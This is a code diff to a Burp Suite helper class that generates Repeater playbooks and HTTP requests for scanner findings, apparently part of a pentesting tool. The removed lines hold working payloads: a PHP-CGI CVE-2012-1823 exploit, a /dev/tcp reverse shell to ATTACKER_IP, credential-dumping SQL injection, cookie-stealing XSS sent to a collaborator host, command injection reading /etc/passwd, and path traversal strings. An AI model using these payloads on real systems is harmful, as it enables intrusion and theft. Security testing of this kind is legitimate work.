@@ -33,9 +33,6 @@ class RepeaterPlaybookEngine:
         if parsed.query:
             q_pairs = urllib.parse.parse_qsl(parsed.query)
             if q_pairs:
-                for k, v in q_pairs:
-                    if any(p in k.lower() for p in ("id", "user", "search", "query", "cat", "item", "page", "file", "url", "cmd", "exec", "name")):
-                        return k
                 return q_pairs[0][0]
         return "param"
 
@@ -77,194 +74,121 @@ class RepeaterPlaybookEngine:
         param = cls._extract_param_name(target_url, finding)
         dbms = cls._detect_dbms(tech_list, finding_text)
         os_env = cls._detect_os(tech_list, finding_text)
-        cve_id = next((c for c in finding.get("cve_ids", []) if "cve-" in c.lower()), "")
-
+        vuln_name = finding.get("name") or finding.get("vulnerability") or "Security Vulnerability"
         cat = cls._categorize_finding(finding)
 
-        # 1. Specialized CVE Playbooks
-        if "cve-2012-1823" in cve_id.lower() or "cve-2012-1823" in finding.get("template_id", "").lower():
-            return {
-                "tab_name": tab_name,
-                "category": "cve_exploit",
-                "vulnerability": "PHP-CGI Remote Code Execution (CVE-2012-1823)",
-                "target_url": target_url,
-                "steps": [
-                    "1. In Burp Repeater, ensure the request is POST.",
-                    "2. Append query string: ?-d+allow_url_include%3don+-d+auto_prepend_file%3dphp://input",
-                    "3. Put PHP code in request body: <?php system('id; uname -a'); ?>",
-                    "4. Click 'Send' and observe command execution output in response.",
-                ],
-                "escalation_payloads": [
-                    "System Info: <?php system('id; uname -a'); ?>",
-                    "Read /etc/passwd: <?php system('cat /etc/passwd'); ?>",
-                    "List webroot: <?php system('ls -la'); ?>",
-                    "Reverse shell: <?php system('bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'); ?>",
-                ],
-                "remediation": "Update PHP to 5.3.12/5.4.2 or disable CGI wrapper mode in web server config.",
-            }
+        # Dynamic retrieval from BurpKnowledgeInterface and PayloadVectorRAG
+        technique = f"Cognitive Pentest Playbook: {vuln_name}"
+        sec_inv = "Application state and wire data must remain invariant under untrusted user input"
+        escalation: List[str] = []
 
-        # 2. SQL Injection
-        if cat == "sqli":
-            if dbms == "mysql":
-                escalation = [
-                    f"Fingerprint Version: {param}=' UNION SELECT 1, @@version #",
-                    f"Current User & DB: {param}=' UNION SELECT 1, CONCAT_WS(':', user(), database()) #",
-                    f"Enumerate Tables: {param}=' UNION SELECT 1, GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=database() #",
-                    f"Dump Credentials: {param}=' UNION SELECT 1, GROUP_CONCAT(CONCAT_WS(':', user, password)) FROM users #",
-                    f"Error-Based Extraction: {param}=' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT @@version), 0x7e)) #",
-                ]
-            elif dbms == "postgresql":
-                escalation = [
-                    f"Fingerprint Version: {param}=' UNION SELECT null, version()--",
-                    f"Current User: {param}=' UNION SELECT null, current_user--",
-                    f"Enumerate Tables: {param}=' UNION SELECT null, table_name FROM information_schema.tables WHERE table_schema='public'--",
-                    f"Time-Based Verification: {param}'; SELECT pg_sleep(5)--",
-                ]
-            elif dbms == "mssql":
-                escalation = [
-                    f"Fingerprint Version: {param}=' UNION SELECT null, @@version--",
-                    f"Current User: {param}=' UNION SELECT null, user_name()--",
-                    f"Command Execution: {param}'; EXEC xp_cmdshell 'whoami'--",
-                ]
-            else:
-                escalation = [
-                    f"Authentication Bypass: {param}=' OR '1'='1'--",
-                    f"Union Extraction: {param}=' UNION SELECT 1, 'vulnerable'--",
-                    f"Time Delay: {param}'; WAITFOR DELAY '0:0:5'--",
-                ]
+        is_exposure = any(k in cat for k in ("EXPOSURE", "CVE", "INFO", "DISCOVERY", "SENSITIVE"))
 
-            return {
-                "tab_name": tab_name,
-                "category": "sqli",
-                "vulnerability": f"SQL Injection ({dbms.upper()}) on parameter '{param}'",
-                "target_url": target_url,
-                "steps": [
-                    f"1. Open Repeater tab '{tab_name}' in Burp Suite.",
-                    f"2. Inspect the '{param}' parameter in the query or body.",
-                    "3. Click 'Send' to confirm response reflection or syntax error.",
-                    f"4. Replace '{param}' with escalation payloads to extract schema and credentials.",
-                ],
-                "escalation_payloads": escalation,
-                "remediation": "Use parameterized queries / prepared statements (e.g. PDO, PreparedStatement). Avoid string concatenation.",
-            }
-
-        # 3. Cross-Site Scripting (XSS)
-        if cat == "xss":
+        if is_exposure:
             escalation = [
-                f"Standard Alert: {param}=<script>alert(document.domain)</script>",
-                f"Image Polyglot: {param}=\"><img src=x onerror=alert(1)>",
-                f"SVG Vector: {param}=\"><svg/onload=alert(document.cookie)>",
-                f"Session Cookie Exfiltration: {param}=<script>fetch('http://COLLABORATOR/?c='+encodeURIComponent(document.cookie))</script>",
-                f"DOM Redirection: {param}=\" onfocus=\"window.location='http://attacker.com'\" autofocus=\"",
+                "Unauthenticated Verification: Send request without Cookie or Authorization header",
+                "Session Separation: Send request with standard unprivileged user session",
+                "Access Control Test: Verify if sensitive resources or administrative endpoints are blocked",
             ]
-            return {
-                "tab_name": tab_name,
-                "category": "xss",
-                "vulnerability": f"Reflected Cross-Site Scripting on parameter '{param}'",
-                "target_url": target_url,
-                "steps": [
-                    f"1. Open Repeater tab '{tab_name}' in Burp Suite.",
-                    f"2. Verify the '{param}' parameter in the request line.",
-                    "3. Click 'Send' and switch to the 'Render' tab or search the raw response body.",
-                    "4. Confirm that HTML special characters (<, >, \", ') are reflected without entity encoding.",
-                ],
-                "escalation_payloads": escalation,
-                "remediation": "Apply contextual output encoding (e.g. OWASP Java Encoder, htmlspecialchars with ENT_QUOTES) and enforce CSP.",
-            }
-
-        # 4. Command Injection (RCE)
-        if cat == "rce":
-            if os_env == "windows":
-                escalation = [
-                    f"Whoami: {param}=& whoami",
-                    f"Network Config: {param}=| ipconfig /all",
-                    f"Directory Listing: {param}=& dir C:\\",
-                    f"File Read: {param}=& type C:\\Windows\\win.ini",
-                ]
-            else:
-                escalation = [
-                    f"ID & Privileges: {param}=; id",
-                    f"System Banner: {param}=| uname -a",
-                    f"Read Passwd: {param}=; cat /etc/passwd",
-                    f"Environment Variables: {param}=; env",
-                    f"Out-of-Band Curl: {param}=; curl http://BURP_COLLABORATOR/",
-                ]
-            return {
-                "tab_name": tab_name,
-                "category": "rce",
-                "vulnerability": f"OS Command Injection ({os_env.upper()}) on parameter '{param}'",
-                "target_url": target_url,
-                "steps": [
-                    f"1. Open Repeater tab '{tab_name}' in Burp Suite.",
-                    f"2. Locate the command parameter '{param}'.",
-                    "3. Click 'Send' and inspect response body for operating system command output.",
-                    "4. Swap payload with escalation commands to verify execution privileges.",
-                ],
-                "escalation_payloads": escalation,
-                "remediation": "Avoid invoking shell interpreters (exec, system, popen); use strictly typed process execution APIs with individual arguments.",
-            }
-
-        # 5. Local File Inclusion / Path Traversal (LFI)
-        if cat == "lfi":
-            escalation = [
-                f"Linux /etc/passwd: {param}=../../../../../../../../etc/passwd",
-                f"PHP Base64 Filter: {param}=php://filter/convert.base64-encode/resource=index.php",
-                f"PHP Config Inclusion: {param}=php://filter/convert.base64-encode/resource=config/config.inc.php",
-                f"Windows win.ini: {param}=..\\..\\..\\..\\..\\..\\..\\..\\windows\\win.ini",
-                f"Null Byte (PHP < 5.3.4): {param}=../../../../../../etc/passwd%00",
+            steps = [
+                f"1. Open Repeater tab '{tab_name}' in Burp Suite.",
+                f"2. Inspect the endpoint at {target_url}.",
+                "3. Click 'Send' to record the exposed HTTP response data.",
+                "4. Strip authentication headers to verify unauthenticated accessibility.",
+                "5. Confirm sensitive attributes (credentials, tokens, debug metadata, or version exposures) in response body.",
             ]
-            return {
-                "tab_name": tab_name,
-                "category": "lfi",
-                "vulnerability": f"Local File Inclusion / Path Traversal on parameter '{param}'",
-                "target_url": target_url,
-                "steps": [
-                    f"1. Open Repeater tab '{tab_name}' in Burp Suite.",
-                    f"2. Observe the file inclusion parameter '{param}'.",
-                    "3. Click 'Send' and check if target file contents (e.g. root:x:0:0) appear in response.",
-                    "4. Use PHP filter payloads to extract application source code in base64 format.",
-                ],
-                "escalation_payloads": escalation,
-                "remediation": "Use an allowlist of valid file identifiers; avoid passing user input directly into filesystem access routines.",
-            }
+        else:
+            try:
+                from core.burp_knowledge_interface import BurpKnowledgeInterface
+                kb = BurpKnowledgeInterface()
+                playbooks = kb.get_playbooks_for_context(
+                    category=cat,
+                    method=finding.get("method", "GET"),
+                    path=target_url,
+                    param_name=param,
+                    param_value=finding.get("extracted_results", ""),
+                    param_location=finding.get("param_location", "query"),
+                    tech_stack=" ".join(tech_list),
+                )
+                if playbooks:
+                    pb = playbooks[0]
+                    technique = pb.technique
+                    sec_inv = pb.security_invariant
+                    for m in pb.mutations[:5]:
+                        label = m.get("label", "payload")
+                        val = m.get("value", "")
+                        escalation.append(f"{label}: {param}={val}")
+            except Exception:
+                pass
 
-        # 6. Generic / Fallback
+            # Supplement with dynamic SecLists RAG payloads
+            try:
+                from core.payload_rag import PayloadVectorRAG
+                rag = PayloadVectorRAG()
+                retrieved = rag.retrieve_payloads(f"{cat} {vuln_name} {param} {' '.join(tech_list)}", top_k=4)
+                for p in retrieved:
+                    raw_p = p.get("payload", "").strip()
+                    if raw_p and not any(raw_p in e for e in escalation):
+                        escalation.append(f"SecLists Evasion: {param}={raw_p}")
+            except Exception:
+                pass
+
+            if not escalation:
+                escalation = [
+                    f"Boundary Probe: {param}='\"--/*><",
+                    f"Differential Mutation: {param}=0 or 1",
+                    f"Protocol Header Probe: X-Forwarded-For: 127.0.0.1",
+                ]
+
+            steps = [
+                f"1. Open Repeater tab '{tab_name}' in Burp Suite.",
+                f"2. Inspect the '{param}' input on {target_url}.",
+                "3. Click 'Send' to record the baseline HTTP response envelope.",
+                f"4. Substitute '{param}' with escalation payloads to test invariance: {sec_inv}.",
+                "5. Inspect response body, status code shifts, and execution delays to verify finding.",
+            ]
+
+        rem = finding.get("remediation")
+        if not rem:
+            rem = f"Apply strict input validation, contextual output encoding, and parameterized interfaces for {vuln_name}."
+
         return {
             "tab_name": tab_name,
-            "category": cat,
-            "vulnerability": finding.get("name", "Vulnerability"),
+            "category": cat.lower(),
+            "vulnerability": f"{vuln_name} on parameter '{param}'" if not is_exposure else vuln_name,
             "target_url": target_url,
-            "steps": [
-                f"1. Open Repeater tab '{tab_name}' in Burp Suite.",
-                "2. Review the pre-populated request headers and parameters.",
-                "3. Click 'Send' to verify the baseline response.",
-                "4. Mutate inputs according to escalation vectors.",
-            ],
-            "escalation_payloads": [
-                f"Parameter fuzzing: probe boundary values on '{param}'",
-                "Method tampering: test GET vs POST vs PUT",
-                "Header tampering: test X-Forwarded-For, Host, and Referer headers",
-            ],
-            "remediation": finding.get("remediation", "Implement robust input validation and defensive authorization checks."),
+            "steps": steps,
+            "escalation_payloads": escalation,
+            "remediation": rem,
         }
 
     @classmethod
     def _categorize_finding(cls, finding: Dict[str, Any]) -> str:
         """Determines the core vulnerability category for playbook generation."""
-        text = f"{finding.get('name', '')} {finding.get('template_id', '')} {finding.get('type', '')}".lower()
-        if "sql" in text:
-            return "sqli"
-        if "xss" in text or "cross-site" in text:
-            return "xss"
-        if "lfi" in text or "traversal" in text or "inclusion" in text:
-            return "lfi"
-        if "rce" in text or "command" in text or "exec" in text or "cgi" in text:
-            return "rce"
-        if "bola" in text or "idor" in text or "authorization" in text:
-            return "bola"
-        if "ssrf" in text or "oast" in text:
-            return "ssrf"
-        return "generic"
+        if finding.get("category"):
+            return str(finding["category"]).strip().upper()
+        if finding.get("type"):
+            return str(finding["type"]).strip().upper()
+        name = finding.get("name", "")
+        return name.split(":")[0].strip().upper() if name else "VULNERABILITY"
+
+    @classmethod
+    def _extract_payload(cls, finding: Dict[str, Any]) -> str:
+        """Extracts the specific injection payload from finding metadata."""
+        for k in ("payload", "vuln_payload", "attack_payload"):
+            if finding.get(k):
+                return str(finding[k])
+        details = finding.get("details") or {}
+        for k in ("payload", "vuln_payload", "attack_payload"):
+            if details.get(k):
+                return str(details[k])
+        raw = finding.get("raw") or {}
+        if raw.get("payload"):
+            return str(raw["payload"])
+        extracted = finding.get("extracted_results") or raw.get("extracted-results") or []
+        if isinstance(extracted, list) and extracted:
+            return str(extracted[0])
+        return ""
 
     @classmethod
     def _build_authentic_request(
@@ -275,52 +199,93 @@ class RepeaterPlaybookEngine:
     ) -> str:
         """
         Constructs an authentic, executable RFC 2616 HTTP request wire format.
-        Preserves session cookies and injects the trigger payload so clicking 'Send' in Burp reproduces the flaw.
+        Preserves session cookies and injects the trigger parameter and payload
+        so clicking 'Send' in Burp reproduces the flaw.
         """
         try:
-            from services.burp_mcp_client import burp_mcp_client
+            from services.burp_mcp_client import BurpMCPClient
         except Exception:
-            burp_mcp_client = None
+            BurpMCPClient = None
 
         active_hdrs = dict(auth_headers or {})
 
-        # If Nuclei/tool provided raw request text, inject auth headers if missing
-        raw_candidate = finding.get("request") or finding.get("raw_request")
-        if raw_candidate and isinstance(raw_candidate, str) and raw_candidate.startswith(("GET ", "POST ", "PUT ", "DELETE ", "PATCH ", "HEAD ", "OPTIONS ")):
-            if "Cookie" in active_hdrs and "Cookie:" not in raw_candidate and "cookie:" not in raw_candidate:
-                # Inject Cookie header right after Host:
-                host_match = re.search(r"(Host:[^\r\n]+[\r\n]+)", raw_candidate, re.IGNORECASE)
+        # Extract target vector parameters
+        param = cls._extract_param_name(matched_at, finding)
+        payload = cls._extract_payload(finding)
+        method = (
+            finding.get("method")
+            or (finding.get("details") or {}).get("method")
+            or (finding.get("raw") or {}).get("method")
+            or "GET"
+        ).upper()
+
+        # If Nuclei/tool provided raw request text, normalize and inject auth headers
+        raw_candidate = finding.get("request") or finding.get("raw_request") or (finding.get("raw") or {}).get("request")
+        if (
+            raw_candidate
+            and isinstance(raw_candidate, str)
+            and raw_candidate.strip().startswith(("GET ", "POST ", "PUT ", "DELETE ", "PATCH ", "HEAD ", "OPTIONS "))
+        ):
+            # Normalize using BurpMCPClient helper if available
+            if BurpMCPClient:
+                normalized = BurpMCPClient.normalize_raw_http_request(raw_candidate, matched_at)
+            else:
+                normalized = raw_candidate
+
+            if "Cookie" in active_hdrs and "Cookie:" not in normalized and "cookie:" not in normalized:
+                host_match = re.search(r"(Host:[^\r\n]+[\r\n]+)", normalized, re.IGNORECASE)
                 if host_match:
-                    raw_candidate = raw_candidate.replace(
+                    normalized = normalized.replace(
                         host_match.group(1),
                         f"{host_match.group(1)}Cookie: {active_hdrs['Cookie']}\r\n"
                     )
-            return raw_candidate
+            return normalized
 
-        # Otherwise construct from URL, method, and active session
-        method = (finding.get("method") or "GET").upper()
+        # Construct high-fidelity request via BurpMCPClient with parameter population
+        body = finding.get("body") or (finding.get("raw") or {}).get("body") or ""
+        effective_param = param if param and param != "param" else None
+        effective_payload = payload if payload else None
+
+        if BurpMCPClient:
+            return BurpMCPClient.build_raw_http_request(
+                method=method,
+                target_url=matched_at,
+                headers=active_hdrs,
+                body=body,
+                param_name=effective_param,
+                payload=effective_payload,
+            )
+
+        # Fallback pure-python builder if BurpMCPClient not loaded
         parsed = urllib.parse.urlparse(matched_at)
         host = parsed.hostname or "127.0.0.1"
-        if parsed.port and parsed.port not in (80, 443):
-            host = f"{host}:{parsed.port}"
+        is_ssl = parsed.scheme.lower() == "https"
+        port = parsed.port or (443 if is_ssl else 80)
+        host_header = f"{host}:{port}" if ((is_ssl and port != 443) or (not is_ssl and port != 80)) else host
 
         path = parsed.path or "/"
-        if parsed.query:
-            path += f"?{parsed.query}"
+        query_pairs = urllib.parse.parse_qsl(parsed.query, keep_blank_values=True)
+        query_dict = dict(query_pairs)
+
+        if method in ("GET", "HEAD", "DELETE") and effective_param and effective_payload:
+            query_dict[effective_param] = effective_payload
+            path = f"{path}?{urllib.parse.urlencode(query_dict)}"
+        elif parsed.query:
+            path = f"{path}?{parsed.query}"
 
         hdrs = {
-            "Host": host,
+            "Host": host_header,
             "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.0.0 Safari/537.36",
             "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
             "Accept-Language": "en-US,en;q=0.9",
             "Connection": "close",
         }
-
-        # Merge active authenticated session cookies and headers
         for k, v in active_hdrs.items():
             hdrs[k] = v
 
-        body = finding.get("body") or ""
+        if method in ("POST", "PUT", "PATCH") and not body and effective_param and effective_payload:
+            body = urllib.parse.urlencode({effective_param: effective_payload})
+
         body_bytes = body.encode("utf-8") if body else b""
         if body or method in ("POST", "PUT", "PATCH"):
             if "Content-Type" not in hdrs and "content-type" not in hdrs:
@@ -333,7 +298,6 @@ class RepeaterPlaybookEngine:
         raw_req = "\r\n".join(lines) + "\r\n\r\n"
         if body:
             raw_req += body
-
         return raw_req
 
     @classmethod
@@ -354,7 +318,7 @@ class RepeaterPlaybookEngine:
             return findings
 
         seeded_count = 0
-        seen_urls = set()
+        seen_keys = set()
 
         for f in findings:
             sev = str(f.get("severity", "")).upper()
@@ -362,9 +326,12 @@ class RepeaterPlaybookEngine:
                 continue
 
             matched_at = f.get("matched_at") or f.get("url") or ""
-            if not matched_at or matched_at in seen_urls:
+            f_name = f.get("name", "Vuln").split(":")[0].strip()
+            param_tag = cls._extract_param_name(matched_at, f)
+            finding_key = (matched_at, f_name, param_tag)
+            if not matched_at or finding_key in seen_keys:
                 continue
-            seen_urls.add(matched_at)
+            seen_keys.add(finding_key)
 
             if seeded_count >= max_tabs:
                 break
@@ -372,10 +339,12 @@ class RepeaterPlaybookEngine:
             # 1. Clean Tab Name
             parsed = urllib.parse.urlparse(matched_at)
             path_tag = parsed.path.rstrip("/").split("/")[-1] or "/"
-            f_name = f.get("name", "Vuln").split(":")[0].strip()
-            tab_name = f"[{sev[:4]}] {f_name[:15]} - {path_tag}"[:45]
+            if param_tag and param_tag != "param":
+                tab_name = f"[{sev[:4]}] {f_name[:12]} - {param_tag[:10]}"[:45]
+            else:
+                tab_name = f"[{sev[:4]}] {f_name[:15]} - {path_tag[:10]}"[:45]
 
-            # 2. Build Authentic HTTP Request with Active Session State
+            # 2. Build Authentic HTTP Request with Active Session State & Parameters
             raw_req = cls._build_authentic_request(f, matched_at, auth_headers=auth_headers)
 
             # 3. Seed Repeater tab via Burp MCP
